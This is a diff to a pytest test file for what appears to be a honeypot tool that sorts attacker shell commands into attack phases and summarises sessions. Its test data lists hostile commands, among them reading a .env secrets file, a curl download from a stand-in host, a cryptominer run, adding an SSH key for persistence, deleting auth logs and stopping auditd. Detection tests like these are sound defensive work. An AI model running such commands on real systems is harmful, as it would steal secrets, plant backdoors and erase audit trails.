@@ -20,7 +20,7 @@ def visit(store, sid, *lines, ip="203.0.113.9", ago=3600, step=9, ended=True, tr
     store.update_session(sid, username=user, ended=end if ended else None, end_reason="closed" if ended else None)  # fmt: skip
 
 
-@pytest.mark.parametrize(("line", "phase"), [("id", "look"), ("cat /srv/app/.env", "secrets"), ("mysql -h db01 -e 'show tables'", "database"), ("ssh deploy@web02", "move"), ("curl http://x.example/a -o a", "tools"), ("./xmrig -o stratum+tcp://pool.example:3333", "impact"), ("echo k >> ~/.ssh/authorized_keys", "stay"), ("echo mysqlish", ""), ("", "")])  # fmt: skip
+@pytest.mark.parametrize(("line", "phase"), [("id", "look"), ("cat /srv/app/.env", "secrets"), ("mysql -h db01 -e 'show tables'", "database"), ("ssh deploy@web02", "move"), ("curl http://x.example/a -o a", "tools"), ("./xmrig -o stratum+tcp://pool.example:3333", "impact"), ("echo k >> ~/.ssh/authorized_keys", "stay"), ("echo mysqlish", ""), ("", ""), ("/bin/busybox TSUNAMI", "test"), ("systemd-detect-virt", "test"), ("python3 --version", "look"), ("ssh -V", "look"), ("chmod 644 a", ""), ("cat /etc/crontab", ""), ("rm -rf /var/log/auth.log", "hide"), ("systemctl stop auditd", "disarm")])  # fmt: skip
 def test_phases(line, phase):
     assert story.phase_of(line) == phase
 
@@ -39,6 +39,12 @@ def test_a_story_stays_short(store):
     told = story.chapters(analyse(store, "a"))
     assert len(told) <= story.MAX_CHAPTERS + 1 and sum(c["count"] for c in told if c["key"].startswith("phase.")) == 120  # fmt: skip
     assert not told[-1]["key"].startswith("end.")
+
+
+def test_a_site_has_no_door(store):
+    store.open_session("a", "203.0.113.9", 1, sensor="web01-http", protocol="http")
+    store.add_command("a", "http", "GET /", 200, "local", 1.0, "")
+    assert story.chapters(analyse(store, "a"))[0]["key"] == "arrival.web"
 
 
 def test_somebody_who_never_came_in(store):
@@ -63,7 +69,7 @@ def test_what_deserves_a_look(store):
     seen = data.watch(store, {"miner1": "C1", "miner2": "C1"})
     assert [(s["id"], s["alike"]) for s in seen["found"]] == [("miner1", 1), ("thief", 0)]
     assert seen["total"] == 6 and seen["rest"] == 2 and seen["silent"] == 1
-    assert "miner2" in seen["ids"] and "noise" not in seen["ids"]
+    assert not {"noise", "now"} & {s["id"] for s in seen["found"]}
 
 
 def test_a_planted_account_is_always_worth_a_look(store):
